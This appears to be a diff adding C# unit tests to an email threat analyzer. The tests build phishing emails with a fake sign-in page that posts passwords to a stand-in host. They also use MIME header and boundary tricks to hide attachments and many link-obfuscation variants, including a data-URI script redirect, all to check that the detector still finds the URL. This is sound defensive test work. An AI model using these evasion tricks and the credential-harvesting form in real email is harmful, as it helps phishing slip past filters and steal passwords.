@@ -419,4 +419,142 @@ public sealed class EmailAnalysisTests
             }));
         }
     }
+
+    private const string AttachedPage = "<html><title>Sign in</title><form action='https://collect.sign-in.cfd/p'><input type=password></form></html>";
+    private const string PageHeaders = "Content-Type: text/html; name=a.html\r\nContent-Disposition: attachment; filename=a.html\r\n";
+
+    private static readonly string EncodedPage = Convert.ToBase64String(System.Text.Encoding.ASCII.GetBytes(AttachedPage));
+
+    private static StaticArtifactAnalysisResult Read(string email) => new StaticArtifactAnalyzer(new IocExtractor()).Analyze("a.eml", System.Text.Encoding.UTF8.GetBytes(email));
+
+    private static string Message(string body, string type = "multipart/mixed; boundary=b") =>
+        $"From: Ana <ana@contoso.example>\r\nTo: bo@contoso.example\r\nSubject: Garden\r\nMIME-Version: 1.0\r\nContent-Type: {type}\r\n\r\n{body}";
+
+    /// <summary>Attackers write headers that every program reads in another way. What one of them shows has to be found.</summary>
+    [Theory]
+    [InlineData("Content-Transfer-Encoding: base64 (a comment)")]
+    [InlineData("Content-Transfer-Encoding: (a comment) base64")]
+    [InlineData("Content-Transfer-Encoding: \"BASE64\";")]
+    [InlineData("Content-Transfer-Encoding : base64")]
+    [InlineData("Content-Transfer-Encoding: 7bit\r\nContent-Transfer-Encoding: base64")]
+    [InlineData("Content-Transfer-Encoding: base64\r\nContent-Transfer-Encoding: 7bit")]
+    public void AttachmentWithAnOddEncoding_IsRead(string header) =>
+        AssertPageIsFound(Message($"--b\r\n{PageHeaders}{header}\r\n\r\n{EncodedPage}\r\n--b--\r\n"));
+
+    [Theory]
+    [InlineData("multipart/mixed; boundary=\"b\"; boundary=\"c\"")]
+    [InlineData("multipart/mixed; boundary=\"c\"; boundary=\"b\"")]
+    [InlineData("multipart/mixed (a comment); boundary=b")]
+    [InlineData("multipart/mixed; boundary*=us-ascii''%62")]
+    [InlineData("multipart/mixed; boundary=other")]
+    [InlineData("multipart/mixed")]
+    [InlineData("text/plain\r\nContent-Type: multipart/mixed; boundary=b")]
+    [InlineData("multipart/mixed; boundary=b\r\nContent-Type: text/plain")]
+    public void PartsWithAnOddBoundary_AreRead(string type) =>
+        AssertPageIsFound(Message($"--b\r\n{PageHeaders}Content-Transfer-Encoding: base64\r\n\r\n{EncodedPage}\r\n--b--\r\n", type));
+
+    [Fact]
+    public void AttachmentsInOddPlaces_AreRead()
+    {
+        var part = $"--b\r\n{PageHeaders}Content-Transfer-Encoding: base64\r\n\r\n{EncodedPage}\r\n";
+        Assert.All(
+        [
+            // Behind the end, with lines that end like those of old computers, behind a blank line, and with more headers than anyone needs
+            Message($"--b\r\n\r\nHello\r\n--b--\r\n{part}--b--\r\n"),
+            Message($"{part}--b--\r\n").Replace("\r\n", "\r", StringComparison.Ordinal),
+            $"\r\n\r\n{Message($"{part}--b--\r\n")}",
+            Message($"--b\r\n{string.Concat(Enumerable.Range(0, 2000).Select(i => $"X-{i}: a\r\n"))}{part["--b\r\n".Length..]}--b--\r\n"),
+
+            // All parts encoded together, an old encoding, and blanks that a server has added to the end of lines
+            Message(Convert.ToBase64String(System.Text.Encoding.ASCII.GetBytes($"{part}--b--\r\n")), "multipart/mixed; boundary=b\r\nContent-Transfer-Encoding: base64"),
+            Message($"--b\r\n{PageHeaders}Content-Transfer-Encoding: x-uuencode\r\n\r\n{Uuencode(AttachedPage)}\r\n--b--\r\n"),
+            Message($"--b\r\n{PageHeaders}Content-Transfer-Encoding: quoted-printable\r\n\r\n{AttachedPage.Replace("=", "=3D", StringComparison.Ordinal).Replace("action", "act=  \r\nion", StringComparison.Ordinal)}\r\n--b--\r\n")
+        ], AssertPageIsFound);
+    }
+
+    private static string Uuencode(string text) => $"begin 644 a.html\r\n{string.Concat(System.Text.Encoding.ASCII.GetBytes(text).Chunk(45).Select(line =>
+        $"{(char)(' ' + line.Length)}{string.Concat(line.Chunk(3).Select(group => string.Concat(new[] { 18, 12, 6, 0 }.Select(shift => (char)(' ' + (((group[0] << 16 | (group.Length > 1 ? group[1] << 8 : 0) | (group.Length > 2 ? group[2] : 0)) >> shift) & 63))))))}\r\n"))}`\r\nend";
+
+    private static void AssertPageIsFound(string email)
+    {
+        var result = Read(email);
+
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/p");
+        Assert.True(result.Verdict == ThreatVerdict.Suspicious, $"{result.Verdict}: {string.Join(" | ", result.Findings)}");
+        Assert.Contains(result.Attachments!, a => a.FileName == "a.html" && a.DetectedFileType == "HTML / Script Document");
+    }
+
+    /// <summary>With two boundaries on every level, the same attachment would be read hundreds of times.</summary>
+    [Fact]
+    public void ManyBoundaries_DoNotMultiplyTheEmail()
+    {
+        var content = Convert.ToBase64String(new byte[2_000_000]);
+        var many = string.Concat(Enumerable.Range(0, 150).Select(i => $"; boundary=b{i}"));
+        var starts = string.Concat(Enumerable.Range(0, 150).Select(i => $"--b{i}\r\nContent-Type: application/octet-stream; name=a\r\nContent-Transfer-Encoding: base64\r\n\r\n"));
+        var nested = content;
+        for (var level = 0; level < 6; level++)
+        {
+            nested = $"--c{level}\r\n--d{level}\r\nContent-Type: multipart/mixed; boundary=c{level - 1}; boundary=d{level - 1}\r\n\r\n{nested}";
+        }
+
+        Assert.All([Message($"{starts}{content}", $"multipart/mixed{many}"), Message(nested, "multipart/mixed; boundary=c5; boundary=d5")], email =>
+        {
+            var before = GC.GetAllocatedBytesForCurrentThread();
+            var result = Read(email);
+
+            Assert.Contains(result.Findings, f => f.Contains("more parts than are analysed") && AnalysisGap.IsIn(f));
+            Assert.InRange(GC.GetAllocatedBytesForCurrentThread() - before, 0, 150_000_000);
+        });
+    }
+
+    /// <summary>No program is wrong when the email contradicts itself, so nobody knows what the recipient has seen.</summary>
+    [Fact]
+    public void EmailThatContradictsItself_IsNotBenign()
+    {
+        Assert.Equal(ThreatVerdict.Benign, Read(Message("--b\r\nContent-Type: text/plain\r\n\r\nHello\r\n--b--\r\n")).Verdict);
+        Assert.All(["Content-Type: text/plain\r\nContent-Type: text/html", "Content-Type: text/plain\r\nContent-Transfer-Encoding: 7bit\r\nContent-Transfer-Encoding: base64", "Content-Type: text/plain\r\nContent-Disposition: inline\r\nContent-Disposition: attachment"], headers =>
+        {
+            var result = Read(Message($"--b\r\n{headers}\r\n\r\nHello\r\n--b--\r\n"));
+            Assert.Equal(ThreatVerdict.Unknown, result.Verdict);
+            Assert.Contains(result.Findings, f => f.Contains("in two ways") && AnalysisGap.IsIn(f));
+        });
+        Assert.Contains(Read(Message($"--b\r\n{string.Concat(Enumerable.Repeat("X: a\r\n", 6000))}Content-Type: text/plain\r\n\r\nHello\r\n--b--\r\n")).Findings, AnalysisGap.IsIn);
+        Assert.Contains(Read(Message("--b\r\nContent-Type: message/external-body; access-type=URL; URL=\"https://files.sign-in.cfd/a\"\r\n\r\nContent-Type: text/html\r\n\r\n--b--\r\n")).Findings, f => f.Contains("https://files.sign-in.cfd/a") && AnalysisGap.IsIn(f));
+    }
+
+    /// <summary>A browser opens all of these, and an address that is not recognised cannot be blocked.</summary>
+    [Theory]
+    [InlineData("<a href='https:collect.sign-in.cfd/p'>x</a>")]
+    [InlineData("<a href='https:\\\\collect.sign-in.cfd\\p'>x</a>")]
+    [InlineData("<a href='//collect.sign-in.cfd/p'>x</a>")]
+    [InlineData("<a href='https://%63ollect.sign-in.cfd/p'>x</a>")]
+    [InlineData("<a href='https://collect\u3002sign-in\uFF0Ecfd/p'>x</a>")]
+    [InlineData("<a href='https://\uFF43ol\u00ADle\u200Bct.sign-in.cfd/p'>x</a>")]
+    [InlineData("<a href='https://\u24D2ollect.sign-in.cfd/p'>x</a>")]
+    [InlineData("<a href='https://\U0001D41Eollect.sign-in.cfd/p'>x</a>", "https://eollect.sign-in.cfd/p")]
+    [InlineData("<a href='https://contoso.example@collect.sign-in.cfd/p'>x</a>", "https://contoso.example@collect.sign-in.cfd/p")]
+    [InlineData("<a href='p'>x</a><base href='https://collect.sign-in.cfd/'>")]
+    [InlineData("<!-- <base href='https://contoso.example/'> --><base href='https://collect.sign-in.cfd/'><a href='p'>x</a>")]
+    [InlineData("<svg><a xlink:href='https://collect.sign-in.cfd/p'><text>x</text></a></svg>")]
+    [InlineData("<!--[if mso]><v:roundrect href='https://collect.sign-in.cfd/p'></v:roundrect><![endif]-->")]
+    [InlineData("<a href='data:text/html;base64,PHNjcmlwdD5sb2NhdGlvbj0naHR0cHM6Ly9jb2xsZWN0LnNpZ24taW4uY2ZkL3AnPC9zY3JpcHQ+'>x</a>")]
+    public void LinkInAnEmail_IsReadLikeABrowserDoes(string html, string address = "https://collect.sign-in.cfd/p") =>
+        Assert.Contains(address, Read(Message($"<html><body><p>Hello</p>{html}</body></html>", "text/html; charset=utf-8")).CarvedIocs.Select(i => i.Value));
+
+    [Fact]
+    public void PageInALink_CountsAsHidden()
+    {
+        var link = $"data:text/html;base64,{Convert.ToBase64String("<script>location='https://collect.sign-in.cfd/p'</script>"u8)}";
+
+        Assert.Equal(20, Read(Message($"<html><body><p>Hello</p><a href='{link}'>x</a></body></html>", "text/html")).RiskScore);
+        Assert.Equal(0, Read(Message("<html><body><p>Hello</p><a href='data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJ'>x</a></body></html>", "text/html")).RiskScore);
+    }
+
+    [Fact]
+    public void AddressInTheSubjectOrInTwoLines_IsFound()
+    {
+        Assert.Contains(Read(Message("Hello", "text/plain").Replace("Garden", "Garden https://collect.sign-in.cfd/p <bo@contoso.example>", StringComparison.Ordinal)).CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/p");
+        Assert.DoesNotContain(Read(Message("Hello", "text/plain").Replace("Garden", "Garden <bo@fabrikam.example>", StringComparison.Ordinal)).CarvedIocs, i => i.Value.Contains("fabrikam", StringComparison.Ordinal));
+        Assert.Contains(Read(Message("Please open <https://collect.sign-\r\nin.cfd/p>.", "text/plain")).CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/p");
+    }
 }
